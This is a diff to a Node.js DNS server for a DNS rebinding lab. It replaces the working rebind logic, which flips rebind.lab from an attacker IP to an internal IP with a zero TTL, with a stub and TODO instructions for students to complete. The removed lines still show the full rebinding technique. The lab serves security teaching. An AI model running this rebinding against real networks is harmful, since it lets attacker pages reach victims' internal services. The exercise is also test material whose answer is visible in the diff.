@@ -3,24 +3,20 @@
 /*
  * Malicious authoritative DNS server for the DNS rebinding lab.
  * -----------------------------------------------------------------------------
- * This is the core of the attack. It is authoritative for `rebind.lab` and
- * answers with a TTL of 0, so the client is told never to cache the record.
+ * This is the OTHER half of the attack (the exploit is the first half). It is
+ * authoritative for `rebind.lab`. You — the attacker — control it.
  *
- * Rebind model: "auto-arm on first query" (no out-of-band control needed, which
- * is also how a real malicious resolver behaves).
+ * YOUR TASK: complete rebindAnswer() below so this resolver performs the actual
+ * DNS rebind. Everything else (the dns2 server, IPv6/AAAA handling, upstream
+ * forwarding, the per-victim clock) is already wired up.
  *
- *   - The first A query for `rebind.lab` starts the clock (armedAt = now) and is
- *     answered with the ATTACKER IP, so the lure page + exploit load.
- *   - For the first REBIND_AFTER seconds  -> ATTACKER IP
- *       (the exploit polls the same-origin URL; it still sees the attacker).
- *   - Then for INTERNAL_HOLD seconds      -> INTERNAL IP
- *       (the "rebind": same-origin fetches now hit the internal service).
- *   - After that it auto-resets, so the very next query starts a fresh cycle.
- *     Just reload the page to run the attack again.
+ * How the clock works: the first A query for `rebind.lab` starts a timer
+ * (armedAt). `rebindAnswer` is then called with how many seconds have passed,
+ * and decides which IP and TTL to return. After the full window the clock
+ * resets, so the next page load starts a fresh cycle.
  *
- * Every answer has TTL 0, so the browser is told never to cache it. Everything
- * that is NOT a lab name is forwarded to a real upstream resolver so the victim
- * container keeps normal connectivity.
+ * Everything that is NOT a lab name is forwarded to a real upstream resolver so
+ * the victim container keeps normal connectivity.
  */
 
 const dns2 = require('dns2');
@@ -41,25 +37,44 @@ const STATIC_RECORDS = {
   'collector.lab': COLLECTOR_IP,
 };
 
-// ---- rebind state ------------------------------------------------------------
-let armedAt = 0; // epoch seconds when the current rebind cycle started
+// ============================================================================
+// YOUR REBIND LOGIC  (complete the two TODOs)
+// ----------------------------------------------------------------------------
+// Decide what to answer for an A query for rebind.lab. `secondsSinceFirstSeen`
+// is how long ago the victim first resolved this name — your rebind clock.
+//
+// The whole point of DNS rebinding:
+//   - For the first REBIND_AFTER seconds, send the victim to the ATTACKER
+//     (10.88.0.10), so your lure page + exploit load from your own server.
+//   - After that, hand out the INTERNAL service's IP (10.88.0.20) for the SAME
+//     name. The hostname never changes, so the browser still thinks it is the
+//     same origin — that flip is the rebind.
+//   - Use a TTL that stops the browser from caching the answer, so it
+//     re-resolves on the next connection and actually sees the new IP.
+//
+// Return { address, ttl }.
+// ============================================================================
+function rebindAnswer(secondsSinceFirstSeen) {
+  // TODO 1 — choose the IP: ATTACKER_IP first, then INTERNAL_IP after
+  //          REBIND_AFTER seconds have passed.
+  const address = ATTACKER_IP; // <-- replace this
+
+  // TODO 2 — choose the TTL that tells the browser to NEVER cache this record.
+  const ttl = 30; // <-- replace this
+
+  return { address, ttl };
+}
 
 function now() {
   return Date.now() / 1000;
 }
 
-function currentPhase() {
-  const elapsed = now() - armedAt;
-  if (elapsed < REBIND_AFTER) return 'ATTACKER';
-  if (elapsed < REBIND_AFTER + INTERNAL_HOLD) return 'INTERNAL';
-  // window elapsed -> auto-reset, ready for the next run
-  armedAt = 0;
-  return 'ATTACKER';
-}
-
 function log(msg) {
   console.log(`[${new Date().toISOString()}] ${msg}`);
 }
+
+// ---- rebind clock ------------------------------------------------------------
+let armedAt = 0; // epoch seconds when the current rebind cycle started
 
 // ---- DNS server --------------------------------------------------------------
 const upstream = dns2.UDPClient({ dns: UPSTREAM_DNS });
@@ -90,21 +105,27 @@ const server = dns2.createServer({
     }
 
     if (name === REBIND_HOST && type === Packet.TYPE.A) {
-      // Auto-arm: the first query of a cycle starts the clock.
+      // Start (or continue) the per-victim clock.
       if (!armedAt) {
         armedAt = now();
-        log(`AUTO-ARM — ${REBIND_HOST} will flip to internal after ${REBIND_AFTER}s`);
+        log(`AUTO-ARM — clock started for ${REBIND_HOST}`);
       }
-      const phase = currentPhase();
-      const ip = phase === 'ATTACKER' ? ATTACKER_IP : INTERNAL_IP;
+      const elapsed = now() - armedAt;
+
+      // >>> your rebindAnswer() decides the IP and TTL <<<
+      const { address, ttl } = rebindAnswer(elapsed);
+
       response.answers.push({
         name,
         type: Packet.TYPE.A,
         class: Packet.CLASS.IN,
-        ttl: 0, // never cache — essential for rebinding
-        address: ip,
+        ttl,
+        address,
       });
-      log(`A ${name} -> ${ip}  [phase=${phase}]`);
+      log(`A ${name} -> ${address}  (ttl ${ttl}, t+${elapsed.toFixed(1)}s)`);
+
+      // After the full window, reset so the next page load starts fresh.
+      if (elapsed >= REBIND_AFTER + INTERNAL_HOLD) armedAt = 0;
       return send(response);
     }
 
